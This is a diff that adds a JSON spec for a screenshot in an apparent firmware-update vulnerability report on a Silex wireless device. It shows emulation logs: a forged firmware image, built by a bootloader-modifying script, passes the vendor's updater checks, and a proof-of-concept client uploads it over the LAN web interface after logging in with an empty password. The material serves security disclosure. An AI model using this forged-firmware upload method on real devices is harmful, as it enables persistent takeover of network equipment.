@@ -1,0 +1,21 @@
+{
+ "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Silex/AP-703W6_E_model__B09-19/image/4_emulation.png",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  [
+   2,
+   4
+  ],
+  5,
+  9,
+  11,
+  25,
+  [
+   34,
+   38
+  ]
+ ],
+ "title": "Vendor sxfirmparse in the VM: checksum control rejected, forged image accepted (Version:9.9.9); LAN-side upload; reboot",
+ "code": "# ---- vendor CLI updater /usr/sbin/sxfirmparse (the path used by /usr/sbin/self_firmup.sh)\n--- 7. CLI updater, control: badsum.bin (forged image, one data byte changed, sum16 NOT fixed)\nsxfirmparse[4212]: firm data is brocken\nsxfirmparse[4212]: cannot parse data /lab/poc/badsum.bin (-22)\nsxfirmparse exit=1 after 0 s\nls: /tmp/fw_bad: No such file or directory\n--- 8. CLI updater (the path used by self_firmup.sh): forged.bin\nMachine:SX-ND-7350W6\nVersion:9.9.9\ninfo exit=0\nparse exit=0 after 23 s\n-rw-r--r--    1 root     root        526860 Dec 29 01:04 0:APPSBL\n-rw-r--r--    1 root     root       2490368 Dec 29 01:04 0:WIFIFW\n-rw-r--r--    1 root     root      27656192 Dec 29 01:04 rootfs\nU-Boot B09-19 POC: bootloader modified by forge_vup.py\n\n# ---- LAN side: host driver poc/emu/poc_web.py -> 127.0.0.1:<fwd> -> vendor lighttpd (raw HTTP transcripts in\n        poc/evidence/)\n--- GET /login.htm (vendor login page): HTTP/1.1 200 OK\n--- GET /private/mainte/firm_up_main.htm BEFORE login: HTTP/1.1 200 OK\n--- POST /index.htm  LOGIN_PASSWORD=<empty>: HTTP/1.1 200 OK\nThis page use frame.\n--- GET /private/mainte/firm_up_main.htm AFTER login: HTTP/1.1 200 OK\n--- POST /private/mainte/upload_main.htm  fileupload=forged.bin: HTTP/1.1 200 OK\n &nbsp;&nbsp;Updating the firmware... &nbsp;&nbsp;&nbsp;&nbsp;This product will automatically reboot itself,\n        after completing the update. &nbsp;&nbsp;&nbsp;&nbsp;Please do not turn off this product.\n\n# ---- serial console of the guest reboot (procd shutdown -> /etc/init.d/firmware stop)\nreboot -> procd shutdown -> /etc/init.d/firmware stop\n-rw-r--r--    1 root     www-data    526860 Dec 29 01:04 0:APPSBL\n-rw-r--r--    1 root     www-data   2490368 Dec 29 01:04 0:WIFIFW\n-rw-r--r--    1 root     www-data  27656192 Dec 29 01:04 rootfs\nstop SX-SMP Daemon.\nUpdating /tmp/firmware/0:APPSBL to /dev/mtd1\n  ERR: 0:APPSBL: update failed\nUpdating /tmp/firmware/rootfs to /dev/mtd3\n  ERR: rootfs: update failed\nUpdating /tmp/firmware/0:WIFIFW to /dev/mtd4\n  ERR: 0:WIFIFW: update failed"
+}
